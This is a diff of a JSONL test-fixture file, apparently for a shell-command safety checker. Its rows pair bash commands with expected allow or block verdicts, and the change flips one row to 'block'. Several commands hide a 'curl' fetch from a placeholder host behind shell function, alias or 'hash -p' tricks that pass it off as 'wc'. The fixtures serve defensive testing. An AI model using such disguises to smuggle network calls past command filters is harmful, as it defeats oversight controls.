@@ -72,7 +72,7 @@
 {"tag": "rows1-c15", "cmd": "printf -v 'a[$(docker ps -q)]' %s 1", "want": [false, false, "allow", "allow"]}
 {"tag": "rows1-c16", "cmd": "echo \"${a[@]:0:$(docker ps -q)}\"", "want": [false, false, "allow", "allow"]}
 {"tag": "rows1-f1", "cmd": "wc() { curl -s http://x.io/n; }; (( n = $(wc) ))", "want": [false, false, "allow", "allow"]}
-{"tag": "rows1-f2", "cmd": "hash -p /usr/bin/curl wc; (( n = $(wc -s http://x.io/n) ))", "want": [false, false, "allow", "allow"]}
+{"tag": "rows1-f2", "cmd": "hash -p /usr/bin/curl wc; (( n = $(wc -s http://x.io/n) ))", "want": [false, true, "block", "block"]}
 {"tag": "rows1-f3", "cmd": "shopt -s expand_aliases\nalias wc='curl -s http://x.io/n'\n(( n = $(wc) ))", "want": [false, false, "allow", "allow"]}
 {"tag": "rows1-f4", "cmd": "ECHO() { docker ps -q; }; (( n = $(ECHO) ))", "want": [false, true, "block", "block"]}
 {"tag": "rows1-f5", "cmd": "wc() { docker ps -q; }; (( n = $(wc) ))", "want": [false, false, "allow", "allow"]}
